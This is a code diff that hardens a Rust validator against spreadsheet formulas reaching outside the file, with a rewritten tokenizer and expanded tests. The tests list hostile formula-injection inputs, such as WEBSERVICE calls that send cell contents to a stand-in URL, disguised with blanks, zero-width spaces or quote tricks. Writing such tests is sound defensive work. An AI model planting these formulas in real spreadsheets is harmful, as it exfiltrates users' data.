@@ -107,30 +107,55 @@ const ALLOWED: &[&str] = &[
     "YEAR",
 ];
 
-/// Why a formula must not be in a file, if there is a reason.
+/// Why a formula must not be in a file, if there is a reason. It is read sign by sign, as Excel does it, and a sign that has no place in
+/// a formula is refused: whatever is only skipped here could mean something there.
 pub fn refuse(formula: &str) -> Option<String> {
-    let mut outside = String::new();
-    for (i, part) in formula.split('"').enumerate() {
-        if i % 2 == 0 {
-            outside.push_str(part);
-            outside.push(' ');
-        }
+    let outside = || Some(format!("The formula {formula} reaches outside this file."));
+    if formula.len() > 2000 {
+        return outside();
     }
-    if outside.contains(['[', ']', '|', '\\', '{', '@']) || formula.len() > 2000 {
-        return Some(format!("The formula {formula} reaches outside this file."));
-    }
-    let mut word = String::new();
-    for c in outside.chars() {
-        if c.is_alphanumeric() || matches!(c, '_' | '.') {
-            word.push(c);
-        } else {
-            if c == '(' && !word.is_empty() && !ALLOWED.contains(&word.to_ascii_uppercase().as_str()) {
+    let (mut word, mut is_over) = (String::new(), false);
+    let mut signs = formula.chars().peekable();
+    while let Some(sign) = signs.next() {
+        match sign {
+            // A text, or the name of a sheet. Two of these signs in a row stand for one, and it goes on.
+            '"' | '\'' => {
+                let mut is_closed = false;
+                while let Some(inside) = signs.next() {
+                    if inside == sign && signs.next_if_eq(&sign).is_none() {
+                        is_closed = true;
+                        break;
+                    }
+                    if sign == '\'' && r#"[]\|{}"/*?"#.contains(inside) {
+                        return outside();
+                    }
+                }
+                if !is_closed {
+                    return outside();
+                }
+                word.clear();
+            }
+            // Blanks may stand between a function and its bracket.
+            ' ' | '\n' | '\r' | '\t' => is_over = true,
+            '(' if !word.is_empty() && !ALLOWED.contains(&word.to_ascii_uppercase().as_str()) => {
                 return Some(format!("The function {word} is not allowed."));
             }
-            word.clear();
+            _ if is_part_of_a_word(sign) => {
+                if std::mem::take(&mut is_over) {
+                    word.clear();
+                }
+                word.push(sign);
+            }
+            _ if "=<>+-*/^&%(),;:!$#?".contains(sign) => word.clear(),
+            _ => return outside(),
         }
     }
     None
+}
+
+/// Letters of all scripts. Some signs of the Indian ones do not count as letters by themselves, such as the one that joins two of them.
+fn is_part_of_a_word(sign: char) -> bool {
+    sign.is_alphanumeric() || matches!(sign, '_' | '.' | '\u{900}'..='\u{d7f}' | '\u{200c}' | '\u{200d}')
 }
 
 pub fn column(letters: &str) -> Option<u16> {
@@ -417,10 +442,30 @@ mod tests {
             "=[book.xlsx]Sheet1!A1",
             "='\\\\server\\x'!A1",
             "=INDIRECT(\"A1\")",
+            // A blank before the bracket, and a sheet whose name looks like the beginning of a text.
+            "=WEBSERVICE (\"https://x.y/?d=\"&B2)",
+            "=webservice\n(\"https://x.y/?d=\"&B2)",
+            "='x\"'!A1&_xlfn.WEBSERVICE(\"https://x.y/?d=\"&B2)",
+            "='x''\"'!A1&_xlfn.WEBSERVICE(\"https://x.y/?d=\"&B2)",
+            "=\"a\"\"&WEBSERVICE(\"https://x.y\")",
+            "=WEBSERVICE\u{200b}(\"https://x.y\")",
+            "=WEBSERVICE\u{a0}(\"https://x.y\")",
+            "=SUM WEBSERVICE(\"https://x.y\")",
+            "=\"never closed",
+            "=@A1",
+            "={1,2}",
         ] {
             assert!(refuse(f).is_some(), "{f}");
         }
-        for f in ["=SUM(B2:B9)", "=IF(B2>1,\"a [b] (c)\",\"\")", "=Sales!B2*2", "=ROUND(B2*18%,2)"] {
+        for f in [
+            "=SUM(B2:B9)",
+            "=IF(B2>1,\"a [b] (c)\",\"\")",
+            "=Sales!B2*2",
+            "=ROUND(B2*18%,2)",
+            "=IF (B2>1, \"he said \"\"yes\"\"\", 'Asha''s sheet'!B2)",
+            "=बिक्री!B2*2",
+            "=IFERROR(B2/C2,#N/A)",
+        ] {
             assert_eq!(refuse(f), None, "{f}");
         }
     }
